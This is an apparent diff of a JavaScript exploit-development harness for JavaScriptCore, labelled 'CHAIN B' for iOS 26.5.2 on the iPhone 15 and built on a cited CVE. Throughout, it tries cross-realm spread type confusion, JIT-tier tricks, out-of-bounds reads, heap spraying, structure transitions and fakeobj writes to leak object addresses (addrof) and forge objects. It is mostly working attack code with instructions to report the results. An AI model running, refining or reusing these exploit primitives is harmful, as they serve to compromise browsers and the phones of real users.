+// protocol and do a direct butterfly copy.
+//
+// CONDITIONS for fast spread (from JSC source patterns):
+//   1. Source array has ArrayWithDouble or ArrayWithContiguous structure
+//   2. No holes in the array
+//   3. No indexed properties on prototype
+//   4. Array is not "having a bad time"
+//
+// Our confused array HAS ArrayWithDouble structure (via case 0x124).
+// If canDoFastSpread returns true, JSC internally does:
+//   memcpy(dst_butterfly, src_butterfly, length * sizeof(EncodedJSValue))
+//
+// This copies RAW bits — no purifyNaN, no ToNumber.
+// The destination butterfly then contains 0xFFFF_ptr at slot[0].
+//
+// HOW TO DETECT:
+//   We need to read the destination butterfly's raw bits.
+//   Option A: Use BigInt64Array over a SAB that overlaps destination butterfly
+//             (shown to not work — different allocators)
+//   Option B: Create a SECOND confused array from the destination
+//             If dst[0] = 0xFFFF_ptr (raw bits), spreading dst creates
+//             another confused array where slot[0] has 0xFFFF_ptr in butterfly.
+//             Reading dst[0] via JIT still → purifyNaN → 0x7ff8.
+//             BUT: if we do [...dst] again, the NEW spread sees ArrayWithDouble
+//             structure on dst, calls canDoFastSpread on dst,
+//             copies dst's butterfly raw → new_dst butterfly has 0xFFFF_ptr.
+//             Infinite recursion of confusion with no way to read...
+//
+//   Option C: Use WASM memory overlap (needs grooming)
+//   Option D: Check if fast spread writes to a TYPED destination
+//             NewArrayWithSpread result — what if destination is NOT a GC array
+//             but a TypedArray? Can we force that?
+//
+// ACTUAL TEST: Create confused array, spread it in a NEW context
+// where do_spread_arr hasn't been warmed — cold function, baseline JIT.
+// Baseline JIT may use different code path that doesn't purify.
+//
+// ALSO TEST: Use spread in a template literal / destructuring / argument position
+// — different IR node than explicit [...x]
+// ============================================================
+async function test2_fast_spread_path() {
+  L.info('=== TEST 2: canDoFastSpread fast path variants ===');
+
+  const victim = { _fs_: 0xBEEF };
+  const foreign = iframeRealm._mkmix(victim);
+  const confused = do_spread_arr(foreign);
+
+  // Variant A: Spread confused into a function argument (not [...x] syntax)
+  // This may hit a different IR node: CallVarargs vs NewArrayWithSpread
+  function consume_spread(...args) {
+    // args[0] should be victim if fast spread copies raw bits
+    rawCopy(args, _rc_buf, 0);
+    return f2i(_rc_buf[0]);
+  }
+  // Warm consume_spread with doubles
+  for (let i = 0; i < 100000; i++) consume_spread(...[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
+  // Now call with confused (triggers Spread into CallVarargs)
+  const spread_arg_bits = consume_spread(...confused);
+  L.info(`Spread into args[0] JIT bits: ${hex(spread_arg_bits)}`);
+  if ((spread_arg_bits >> 48n) === 0xffffn) L.crit(`FAST SPREAD ARG: ${hex(spread_arg_bits)} ← ADDROF!`);
+
+  // Variant B: Spread confused as array literal element
+  // [0, ...confused, 0] — the confused slice sits inside a larger array
+  function wrap_spread(x) { return [0, ...x, 0]; }
+  for (let i = 0; i < 100000; i++) wrap_spread([1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
+  const wrapped = wrap_spread(confused);
+  rawCopy(wrapped, _rc_buf, 1);
+  const wrap_bits = f2i(_rc_buf[0]);
+  L.info(`[0, ...confused, 0][1] JIT bits: ${hex(wrap_bits)}`);
+  if ((wrap_bits >> 48n) === 0xffffn) L.crit(`WRAP SPREAD: ${hex(wrap_bits)} ← ADDROF!`);
+
+  // Variant C: Apply spread — Function.prototype.apply
+  // apply internally spreads the array — may use a C++ fast path
+  function sink(a,b,c,d,e,f,g,h) {
+    rawCopy([a,b,c,d,e,f,g,h], _rc_buf, 0);
+    return f2i(_rc_buf[0]);
+  }
+  for (let i = 0; i < 100000; i++) sink.apply(null, [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
+  const apply_bits = sink.apply(null, confused);
+  L.info(`Function.apply(confused)[0] JIT bits: ${hex(apply_bits)}`);
+  if ((apply_bits >> 48n) === 0xffffn) L.crit(`APPLY SPREAD: ${hex(apply_bits)} ← ADDROF!`);
+
+  // Variant D: Reflect.apply
+  for (let i = 0; i < 100000; i++) Reflect.apply(sink, null, [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
+  const ref_bits = Reflect.apply(sink, null, confused);
+  L.info(`Reflect.apply(confused)[0] JIT bits: ${hex(ref_bits)}`);
+  if ((ref_bits >> 48n) === 0xffffn) L.crit(`REFLECT.APPLY: ${hex(ref_bits)} ← ADDROF!`);
+
+  // Variant E: Math.max(...confused) — builtin spread, C++ fast path
+  // Math.max reads each element via ToNumber — but if fast spread bypasses JS...
+  const max_val = Math.max(...confused);
+  L.info(`Math.max(...confused) = ${max_val} (NaN if obj at slot[0])`);
+
+  // Variant F: Array.of(...confused) — spreads into Array.of internal
+  function make_of(x) { return Array.of(...x); }
+  for (let i = 0; i < 100000; i++) make_of([1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
+  const of_arr = make_of(confused);
+  rawCopy(of_arr, _rc_buf, 0);
+  const of_bits = f2i(_rc_buf[0]);
+  L.info(`Array.of(...confused)[0] JIT bits: ${hex(of_bits)}`);
+  if ((of_bits >> 48n) === 0xffffn) L.crit(`ARRAY.OF SPREAD: ${hex(of_bits)} ← ADDROF!`);
+
+  // Variant G: Spread in Promise.all / Promise.race (C++ internal)
+  try {
+    const p_arr = await Promise.all(confused.map((v,i) => Promise.resolve(i === 0 ? v : v)));
+    L.info(`Promise.all(confused)[0] type: ${typeof p_arr[0]}`);
+  } catch(e) {
+    L.info(`Promise.all threw: ${e.message}`);
   }
 }
 
 // ============================================================
-// TEST 6: Length confusion — try to make JIT believe confused array is longer
-// If we can extend the confused array's length, OOB reads expose butterfly
-// of the NEXT allocated object.
+// TEST 3: getSpreadLengthFromInlineCallFrame — OOB read via wrong length
+//
+// When a spread happens inside an INLINED function call, JSC tracks the
+// argument count via the inline call frame. If the length is wrong
+// (bug in getSpreadLengthFromInlineCallFrame), JSC reads MORE elements
+// than the array has → reads past butterfly end → adjacent heap.
+//
+// To trigger inline spread:
+//   1. Function A calls Function B which returns [...args]
+//   2. Function A is inlined into Function C
+//   3. The spread in B uses the inline call frame's argument count
+//   4. If that count is wrong, B reads past its args
+//
+// We try to trigger this with cross-realm inlined calls.
 // ============================================================
-async function test6_length_confusion() {
-  L.info('=== TEST 6: OOB via confused array — butterfly adjacency ===');
+async function test3_inline_spread_oob() {
+  L.info('=== TEST 3: Inline call frame spread OOB ===');
 
-  // Spray N confused arrays rapidly
-  // Their butterflies should be adjacent in GC aux heap
-  // OOB from confusedA[8] should read confusedB's butterfly[0] (another JSValue ptr)
+  const victim = { _il_: 0xCAFE };
 
-  const N = 500;
-  const victims = [];
-  const confused_arrays = [];
+  // Setup: function that spreads its arguments
+  function spread_args() { return [...arguments]; }
+  function spread_rest(...args) { return [...args]; }
 
-  for (let i = 0; i < N; i++) {
-    const v = { _oob_: i };
-    victims.push(v);
-    const f = iframeRealm._mkmix(v);
-    confused_arrays.push(do_spread_arr(f));
+  // Warm with known sizes
+  for (let i = 0; i < 100000; i++) {
+    spread_args(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
+    spread_rest(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
   }
 
-  L.info(`Sprayed ${N} confused arrays`);
+  // Now call with victim as first arg — spread_args should produce [victim, 1.1, ...]
+  const result_args = spread_args(victim, 1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7);
+  rawCopy(result_args, _rc_buf, 0);
+  const args_bits = f2i(_rc_buf[0]);
+  L.info(`spread_args(victim,...)[0] JIT bits: ${hex(args_bits)}`);
+  if ((args_bits >> 48n) === 0xffffn) L.crit(`INLINE ARGS SPREAD: ${hex(args_bits)} ← ADDROF!`);
 
-  // Try OOB access beyond length=8 using different JIT patterns
-  // The JIT bounds-checks based on confused.length
-  // BUT the confused array has ArrayWithDouble structure — does JSC
-  // use the butterfly vectorLength (which might differ from publicLength)?
+  // Test: inlined cross-realm spread
+  // iframe creates array via inline function, we spread that
+  const foreign_inline = iframeRealm._mkinline(victim, 8);
+  L.info(`foreign_inline length: ${foreign_inline.length}, [0] type: ${typeof foreign_inline[0]}`);
+  const confused_inline = do_spread_arr(foreign_inline);
+  rawCopy(confused_inline, _rc_buf, 0);
+  const inline_bits = f2i(_rc_buf[0]);
+  L.info(`confused_inline[0] JIT bits: ${hex(inline_bits)}`);
+  if ((inline_bits >> 48n) === 0xffffn) L.crit(`INLINE CONFUSED: ${hex(inline_bits)} ← ADDROF!`);
 
-  // Check if any confused array's slot[8] is accessible
-  function try_oob_8(arr) {
-    // The JIT will check: 8 < arr.length (8) → false → return undefined
-    // UNLESS the array's Structure causes different length tracking
-    return arr[8];  // Expected: undefined (bounds checked)
+  // Test: variadic spread with mismatched warm/cold sizes
+  // Warm with 8-element array, then call with 16-element confused array
+  // JIT may use the 8-element size for bounds and read OOB
+  const big_foreign = iframeRealm._mk16(victim);
+  const big_confused = do_spread_arr(big_foreign);
+  L.info(`big_confused length: ${big_confused.length}, [0] type: ${typeof big_confused[0]}`);
+
+  function spread_to_sum(x) {
+    const r = [...x];
+    let s = 0;
+    for (let i = 1; i < r.length; i++) s += r[i];
+    return s;
   }
+  for (let i = 0; i < 100000; i++) spread_to_sum([1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
 
-  for (let i = 0; i < 5; i++) {
-    const val = try_oob_8(confused_arrays[i]);
-    L.info(`confused_arrays[${i}][8] = type:${typeof val} val:${val}`);
-  }
+  // Now call with 16-element confused array
+  const big_result = spread_to_sum(big_confused);
+  L.info(`spread_to_sum(big_confused[16]) sum = ${big_result}`);
 
-  // Try: use rawCopy which is JIT-compiled without bounds check
-  // rawCopy reads src[idx] unconditionally in JIT (no bounds check guard)
-  // For idx=8 on a length=8 array, JSC WILL check... unless it's inlined
-
-  // Warm rawCopyOOB for a large array
-  const big_arr = new Float64Array(32);
-  function rawCopyOOB(src, dst, idx) { dst[0] = src[idx]; }
-  const warm16 = [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8,9.9,10.1,11.1,12.1,13.1,14.1,15.1,16.1];
-  for (let i = 0; i < 100000; i++) rawCopyOOB(warm16, big_arr, i & 15);
-  L.ok('rawCopyOOB warmed with 16-element array');
-
-  // Now try with confused array (length=8) at idx=8,9,10,11,12,13,14,15
-  L.info('OOB reads via JIT rawCopyOOB on confused arrays:');
-  let oob_found = 0;
-  for (let i = 0; i < N && oob_found < 5; i++) {
-    for (let oi = 8; oi < 16; oi++) {
-      try {
-        rawCopyOOB(confused_arrays[i], big_arr, oi);
-        const bits = f2i(big_arr[0]);
-        if ((bits >> 48n) === 0xffffn) {
-          L.crit(`confused_arrays[${i}][${oi}] OOB: ${hex(bits)} ← JSValue PTR!`);
-          L.crit(`  addr = ${hex(bits & 0xffffffffffffn)}`);
-          oob_found++;
-        } else if (bits !== 0n && bits !== 0x7ff8000000000000n) {
-          L.warn(`confused_arrays[${i}][${oi}] OOB: ${hex(bits)} (interesting)`);
-        }
-      } catch(e) {
-        if (i === 0 && oi === 8) L.info(`OOB access threw: ${e.message}`);
-        break;
-      }
+  // Check all 16 slots of big_confused for pointer patterns
+  L.info('big_confused slot scan (looking for 0xFFFF... at any slot):');
+  const bc_buf = new Float64Array(16);
+  for (let i = 0; i < 16; i++) {
+    rawCopy(big_confused, bc_buf, i);
+    const bits = f2i(bc_buf[0]);
+    if ((bits >> 48n) === 0xffffn) {
+      L.crit(`  big_confused[${i}]: ${hex(bits)} ← JSValue PTR!`);
+    } else if (bits !== 0x7ff8000000000000n) {
+      L.info(`  big_confused[${i}]: ${hex(bits)}`);
     }
   }
-  if (oob_found === 0) L.info('No OOB JSValue pointers found');
+  L.info(`  big_confused[0]: ${hex(f2i((() => { rawCopy(big_confused, bc_buf, 0); return bc_buf[0]; })()))} (expected 0x7ff8...)`);
 }
 
 // ============================================================
-// TEST 7: Use the confused array as a DATA EXFIL channel
-// Since confused[0] = victim (confirmed), and JIT reads give 0x7ff8...
-// What if we use confused[0] IDENTITY to infer position?
+// TEST 4: Baseline JIT (no FTL) — does baseline avoid purifyNaN?
 //
-// HEAP SPRAY BINARY SEARCH:
-// 1. Spray 2^N marker objects at known relative positions
-// 2. For each confused array: check confused[0] === marker[i] for each i
-// 3. The matching i tells us WHICH marker is at slot[0]
-// 4. Use that to infer approximate heap position
+// FTL (highest JIT tier) has the purifyNaN optimization.
+// Baseline JIT (lowest tier, runs after ~6 calls) may NOT have it.
+// If we call a function only ~10 times (baseline tier), it uses
+// different codegen that might return raw bits from loadDouble.
 //
-// This is NOT addrof but it's a RELATIVE position oracle.
-// If we know marker[i] is at position BASE + i * STRIDE,
-// and victim is marker[i], then victim addr ≈ BASE + i * STRIDE.
-// But we still don't know BASE.
+// Strategy: Create a NEW function each time (avoid FTL compilation)
+// Use eval() to create fresh functions that only run a few times
 // ============================================================
-async function test7_identity_oracle() {
-  L.info('=== TEST 7: Identity oracle — infer relative heap position ===');
+async function test4_baseline_jit() {
+  L.info('=== TEST 4: Baseline JIT — may skip purifyNaN ===');
 
-  // Create N objects, store them in an array
-  // Create N confused arrays, one per object
-  // Check confused[0] === objects[i] to find which is at slot[0]
-  // (This just confirms our victim placement, not addrof)
+  const victim = { _bl_: 0xDEAD };
+  const foreign = iframeRealm._mkmix(victim);
+  const confused = do_spread_arr(foreign);
 
-  const N = 10;
-  const test_victims = [];
-  const test_confused = [];
+  // Create a function that runs exactly once (interpreter only — no JIT)
+  // Interpreter: sees object, returns object (type=object)
+  const interp_result = (new Function('arr', 'return arr[0];'))(confused);
+  L.info(`new Function (interpreter): type=${typeof interp_result} val=${interp_result?._t1_}`);
 
-  for (let i = 0; i < N; i++) {
-    const v = { _oracle_: i };
-    test_victims.push(v);
-    const f = iframeRealm._mkmix(v);
-    test_confused.push(do_spread_arr(f));
-  }
-
-  // Verify: confused[i][0] === test_victims[i]
-  for (let i = 0; i < N; i++) {
-    const match = test_confused[i][0] === test_victims[i];
-    L.info(`confused[${i}][0] === test_victims[${i}]: ${match} (val: ${test_confused[i][0]?._oracle_})`);
-  }
-
-  // The important test: use weakref to detect GC without freeing the object
-  // Then after GC, check if the butterfly moved (it shouldn't — GC is non-moving)
-  if (typeof WeakRef !== 'undefined') {
-    const wr = new WeakRef(test_victims[0]);
-    for (let g = 0; g < 10; g++) new Array(100000).fill(0);
-    const still_alive = wr.deref();
-    L.info(`WeakRef after GC: ${still_alive ? 'alive' : 'collected'}`);
-    if (still_alive) {
-      L.info(`confused[0][0] still === victim: ${test_confused[0][0] === test_victims[0]}`);
+  // Create a function that runs ~10 times (baseline JIT tier)
+  // At 6-7 calls, JSC enters baseline JIT
+  let baseline_bits = 0n;
+  for (let attempt = 0; attempt < 3; attempt++) {
+    const fn_src = `
+      var _b = new Float64Array(1);
+      var _bi = new BigUint64Array(_b.buffer);
+      function bl_read(arr) { _b[0] = arr[0]; return _bi[0]; }
+      var r = 0n;
+      for (var i = 0; i < 8; i++) r = bl_read(arr_ref);
+      r;
+    `;
+    // Run 8 times to hit baseline but NOT FTL (FTL kicks in at ~100-1000)
+    const fn = new Function('arr_ref', fn_src);
+    baseline_bits = fn(confused);
+    L.info(`Baseline JIT attempt ${attempt}: bits=${hex(baseline_bits)}`);
+    if ((baseline_bits >> 48n) === 0xffffn) {
+      L.crit(`BASELINE JIT: ${hex(baseline_bits)} ← RAW JSVALUE! ADDROF!`);
+      break;
     }
   }
 
-  // Key test: Can we use the confused array to pass the victim's
-  // JSValue to Atomics.store (Integer path)?
-  // Atomics.store(Int32Array, 0, confused[0]) calls ToInt32(confused[0])
-  // ToInt32(object) → ToNumber → valueOf (if exists) → ToInt32
-  // The low 32 bits of the pointer would come through if valueOf returns them!
+  // Also try: DFG without FTL — run ~100 times (DFG tier, before FTL)
+  // DFG may have different purifyNaN behavior than FTL
+  const dfg_fn = new Function('arr_ref', `
+    var _b2 = new Float64Array(1);
+    var _bi2 = new BigUint64Array(_b2.buffer);
+    function dfg_read(arr) { _b2[0] = arr[0]; return _bi2[0]; }
+    var r2 = 0n;
+    for (var i = 0; i < 100; i++) r2 = dfg_read(arr_ref);
+    r2;
+  `);
+  const dfg_bits = dfg_fn(confused);
+  L.info(`DFG tier (~100 calls): bits=${hex(dfg_bits)}`);
+  if ((dfg_bits >> 48n) === 0xffffn) L.crit(`DFG: ${hex(dfg_bits)} ← RAW JSVALUE! ADDROF!`);
+}
 
-  // Set up victim with valueOf returning raw low-32-bits of a known structure
-  // We still don't know the pointer... but let's probe:
-  const sab_probe = new SharedArrayBuffer(8);
-  const i32_probe = new Int32Array(sab_probe);
-  const specific_victim = { _specific_: 0xDEEF };
-  const specific_foreign = iframeRealm._mkmix(specific_victim);
-  const specific_confused = do_spread_arr(specific_foreign);
+// ============================================================
+// TEST 5: Fakeobj direction — write double, read as object
+//
+// The DOC says fakeobj works:
+//   f64[0] = addr_double  → writes raw bits to backing
+//   confused_array[0]     → reads as JSValue → returns object at that address
+//
+// We know confused[0] via interpreter = object (confirmed).
+// What if we WRITE to confused[0] via interpreter FIRST?
+// confused[0] = some_double_as_jsvalue → stores that double's bits to butterfly[0]
+// Then confused[0] via interpreter → tries to dereference those bits as a JSCell
+// If the bits point to a valid JSCell structure, we get a "fake object"
+//
+// SIMPLER TEST: What does confused[0] = known_double do?
+// This exercises the WRITE path of the type confusion.
+// After write: confused[0] should hold the double bits in butterfly[0].
+// After write: re-read confused[0] via interpreter → what type comes back?
+//
+// If write path stores raw bits and read path returns them as object,
+// we have fakeobj without needing addrof first.
+// We just need to know WHICH address to fake.
+//
+// BOOTSTRAP: Use a known JSC structure address from the doc.
+// ============================================================
+async function test5_fakeobj_write() {
+  L.info('=== TEST 5: Fakeobj write direction ===');
 
-  // Atomics.store with confused[0] (object) → ToInt32 → Atomics store
-  Atomics.store(i32_probe, 0, specific_confused[0] | 0);
-  const low32 = Atomics.load(i32_probe, 0);
-  L.info(`Atomics.store(confused[0]|0): low32 = 0x${(low32>>>0).toString(16)}`);
-  L.info('(If non-zero: might be low 32 bits of pointer — but ToInt32 of NaN is 0)');
+  const victim = { _fk_: 0xAAAA };
+  const foreign = iframeRealm._mkmix(victim);
+  const confused = do_spread_arr(foreign);
+
+  // Before write: confirm confused[0] = victim
+  L.info(`Before write: confused[0] type=${typeof confused[0]} _fk_=${confused[0]?._fk_}`);
+
+  // Write a known double to confused[0] via interpreter
+  // The interpreter sees confused as ArrayWithContiguous and writes as JSValue
+  // Writing a double: JSC converts via JSValue::JSValue(double) = EncodeAsDouble
+  // EncodeAsDouble: if pure NaN → purifyNaN; else store raw bits
+  // So writing 1.5 (a valid double) stores its IEEE754 bits as JSValue in butterfly[0]
+  // Then confused[0] via interpreter: reads JSValue from butterfly[0]
+  // Those JSValue bits = IEEE754(1.5) = 0x3ff8000000000000
+  // This is NOT a valid JSCell (top bits should be 0xFFFF)
+  // JSC dereferences 0x3ff8000000000000 as a pointer → crash OR returns garbage
+
+  // Safe test: write a small number, read back via interpreter
+  const before = confused[0];  // victim object
+  confused[0] = 1.5;  // write double via interpreter path
+  const after_interp = confused[0];  // read back via interpreter
+  L.info(`After write 1.5: type=${typeof after_interp} val=${after_interp}`);
+
+  rawCopy(confused, _rc_buf, 0);
+  const after_jit = f2i(_rc_buf[0]);
+  L.info(`After write 1.5: JIT bits=${hex(after_jit)}`);
+  // Expected: JIT reads 1.5 (0x3ff8000000000000) since it's not a NaN
+
+  // Write a NaN-ish value that's close to a JSValue pointer
+  // Use a "safe" fake address that won't crash: point to our known array
+  // We don't have addrof yet, so we'll just write different doubles and check
+  // what the interpreter returns
+
+  // Test: write 0 (Int32 false?), read back
+  confused[0] = 0;
+  const r0 = confused[0];
+  rawCopy(confused, _rc_buf, 0);
+  const b0 = f2i(_rc_buf[0]);
+  L.info(`After write 0: interp type=${typeof r0} val=${r0}, JIT bits=${hex(b0)}`);
+
+  // Test: write undefined (JSValue undefined = 0xa)
+  // Can't write undefined to a double array directly... it stores as hole or NaN
+  confused[0] = undefined;
+  const ru = confused[0];
+  rawCopy(confused, _rc_buf, 0);
+  const bu = f2i(_rc_buf[0]);
+  L.info(`After write undefined: interp type=${typeof ru}, JIT bits=${hex(bu)}`);
+
+  // Test: write null (JSValue null = special encoding)
+  confused[0] = null;
+  const rn = confused[0];
+  rawCopy(confused, _rc_buf, 0);
+  const bn = f2i(_rc_buf[0]);
+  L.info(`After write null: interp type=${typeof rn}, JIT bits=${hex(bn)}`);
+
+  // Key observation: after writing different values to confused[0],
+  // what do the JIT bits look like? This tells us the WRITE path encoding.
+  // If write 1.5 → JIT reads 0x3ff8000000000000 (the double's bits), write path = raw
+  // If write 1.5 → JIT reads 0x7ff8000000000000 (purified), write path also purifies
+}
+
+// ============================================================
+// TEST 6: Structure transition attack — make JSC re-evaluate the confused array
+//
+// After confusion: confused has ArrayWithDouble Structure.
+// What if we FORCE a structure transition on confused?
+//   confused.length = 9  → might transition to SlowPutArrayStorage
+//   confused[-1] = 1.1   → triggers non-index property
+//   Object.defineProperty(confused, 0, {get: ...}) → definitely transitions
+//
+// After transition, confused has a DIFFERENT structure.
+// JSC's abstract value for confused may now be WRONG (stale).
+// If JIT still uses old structure proof (ArrayWithDouble), it reads wrong.
+// But the NEW storage type might store things differently.
+//
+// Also: can we EXTEND the confused array and read OOB?
+// If we set confused.length = 100, JSC may extend the butterfly.
+// The extended slots might overlap adjacent allocations.
+// ============================================================
+async function test6_structure_transition() {
+  L.info('=== TEST 6: Structure transition on confused array ===');
+
+  const victim = { _st_: 0xBEEF };
+  const foreign = iframeRealm._mkmix(victim);
+  const confused = do_spread_arr(foreign);
+
+  L.info(`Before transition: confused.length=${confused.length} [0] type=${typeof confused[0]}`);
+
+  // Transition 1: Extend length (may reallocate butterfly)
+  confused.length = 32;
+  L.info(`After length=32: confused.length=${confused.length}`);
+
+  // Read the extended slots — they might be uninitialized or contain adjacent heap data
+  L.info('Extended slots (indices 8-15):');
+  for (let i = 8; i < 16; i++) {
+    rawCopy(confused, _rc_buf, i);
+    const bits = f2i(_rc_buf[0]);
+    if ((bits >> 48n) === 0xffffn) {
+      L.crit(`confused[${i}] after extend: ${hex(bits)} ← JSValue PTR!`);
+    } else if (bits !== 0n && bits !== 0x7ff8000000000000n) {
+      L.warn(`confused[${i}] after extend: ${hex(bits)} (interesting)`);
+    } else {
+      L.info(`confused[${i}] after extend: ${hex(bits)}`);
+    }
+  }
+
+  // Check slot[0] still works
+  rawCopy(confused, _rc_buf, 0);
+  L.info(`confused[0] after extend: ${hex(f2i(_rc_buf[0]))}`);
+  L.info(`confused[0] interp after extend: type=${typeof confused[0]}`);
+
+  // Transition 2: Add non-index property → forces structure change
+  const foreign2 = iframeRealm._mkmix(victim);
+  const confused2 = do_spread_arr(foreign2);
+  confused2.extra = 'prop';  // non-index property → structure transition
+  L.info(`After adding .extra: confused2[0] type=${typeof confused2[0]}`);
+  rawCopy(confused2, _rc_buf, 0);
+  L.info(`confused2[0] JIT bits: ${hex(f2i(_rc_buf[0]))}`);
+
+  // Transition 3: Push extra elements → might extend butterfly into uncharted territory
+  const foreign3 = iframeRealm._mkmix(victim);
+  const confused3 = do_spread_arr(foreign3);
+  // Push many elements to force butterfly reallocation
+  for (let i = 0; i < 24; i++) confused3.push(i * 1.1);
+  L.info(`After 24 pushes: confused3.length=${confused3.length}`);
+
+  // Now scan ALL slots for JSValue patterns
+  L.info('Scanning all 32 slots of extended confused3:');
+  let ptrs_found = 0;
+  const big_buf = new Float64Array(32);
+  for (let i = 0; i < confused3.length && i < 32; i++) {
+    rawCopy(confused3, big_buf, i);
+    const bits = f2i(big_buf[0]);
+    if ((bits >> 48n) === 0xffffn) {
+      L.crit(`confused3[${i}]: ${hex(bits)} ← JSValue PTR!`);
+      ptrs_found++;
+    }
+  }
+  if (ptrs_found === 0) L.info('No JSValue pointers in extended array');
 }
 
 // ============================================================
@@ -803,40 +647,36 @@ async function test7_identity_oracle() {
 // ============================================================
 async function main() {
   L.crit('=== CHAIN B: iOS 26.5.2 / iPhone 15 / A16 / arm64e ===');
-  L.info('Stage 1: CVE-2026-112659 — v15');
-  L.info('KEY: CVE doc confirms NewArrayWithSpread(0x124) globalObjectFor bug');
-  L.info('Standard addrof uses shared backing between confused array + Float64Array');
+  L.info('Stage 1: CVE-2026-112659 — v16');
+  L.info('KEY ANGLES: canDoFastSpread bulk copy + inline frame OOB + Int32 bypass + baseline JIT');
   L.info('='.repeat(60));
 
   await init();
   await jit_warmup();
 
   L.info('');
-  await test1_f64_set_fastpath();
+  await test1_int32_bypass();
   L.info('');
-  await test2_double_spread();
+  await test2_fast_spread_path();
   L.info('');
-  await test3_read_paths();
+  await test3_inline_spread_oob();
   L.info('');
-  await test4_typed_array_as_foreign();
+  await test4_baseline_jit();
   L.info('');
-  await test5_aggressive_sab();
+  await test5_fakeobj_write();
   L.info('');
-  await test6_length_confusion();
-  L.info('');
-  await test7_identity_oracle();
+  await test6_structure_transition();
 
   L.info('');
   L.info('='.repeat(60));
-  L.crit('v15 RESULTS — copy FULL log. Report ALL:');
-  L.info('T1: Float64Array.set(confused) slot[0] bits — 0xFFFF... or 0x7ff8...?');
-  L.info('T2: double-spread [...confused] slot[0] JIT bits — same or different?');
-  L.info('T3: Which read paths show object vs number at confused[0]?');
-  L.info('    DataView.setFloat64(confused[0]) result?');
-  L.info('T4: new Float64Array(confused) slot[0] bits?');
-  L.info('T5: SAB grooming results for each size (64, 72, 80, 128, 256)?');
-  L.info('T6: OOB results — did any [8+] slot show 0xFFFF... pointer?');
-  L.info('T7: confused[0] === victim confirmed? Atomics.store low32 value?');
+  L.crit('v16 RESULTS — copy FULL log. Report ALL:');
+  L.info('T1: Int32 bypass — any slot show 0x00000000_IIIIIIII pattern?');
+  L.info('T2: canDoFastSpread — did ANY spread variant return 0xFFFF... bits?');
+  L.info('    Which variant: args spread / wrap / apply / reflect / Array.of?');
+  L.info('T3: Inline spread OOB — big_confused any slot with 0xFFFF...?');
+  L.info('T4: Baseline JIT bits — same 0x7ff8 or different?');
+  L.info('T5: Fakeobj write — JIT bits after writing 1.5, 0, null, undefined?');
+  L.info('T6: Structure transition — extended slots show 0xFFFF... or interesting bits?');
   L.info('='.repeat(60));
 }
 
